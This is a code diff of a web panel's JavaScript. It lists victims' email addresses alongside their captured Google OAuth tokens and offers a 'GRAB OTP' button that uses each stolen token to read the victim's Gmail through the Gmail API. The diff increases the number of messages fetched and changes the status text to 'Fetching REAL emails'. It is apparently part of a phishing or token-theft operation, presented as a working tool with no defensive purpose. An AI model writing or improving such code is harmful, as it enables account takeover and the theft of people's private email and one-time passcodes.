@@ -52,27 +52,24 @@
             tbody.innerHTML = "";
             if(data) {
                 for(let key in data) {
-                    // Restore original email by replacing underscore back to dot
                     const realEmail = data[key].originalEmail || key.replace(/_/g, '.');
                     tbody.innerHTML += `<tr><td>${realEmail}</td><td>${data[key].lastLogin}</td>
                     <td><button class="btn-view" onclick="loadMails('${realEmail}', '${data[key].token}')">GRAB OTP</button></td></tr>`;
                 }
-            } else {
-                tbody.innerHTML = "<tr><td colspan='3' style='text-align:center'>No one has logged in yet.</td></tr>";
             }
         });
 
         async function loadMails(email, token) {
             document.getElementById('targetEmail').innerText = "Reading: " + email;
             document.getElementById('mail-overlay').style.display = "block";
-            document.getElementById('mailsList').innerHTML = "Searching Google Server for OTP...";
+            document.getElementById('mailsList').innerHTML = "Fetching REAL emails from Google...";
 
             try {
-                const res = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=5`, {
+                const res = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=10`, {
                     headers: { 'Authorization': `Bearer ${token}` }
                 });
                 const data = await res.json();
-                if(!data.messages) throw new Error("Access Token Expired or Invalid");
+                if(!data.messages) throw new Error("Invalid Access Token");
 
                 let html = "";
                 for(let m of data.messages) {
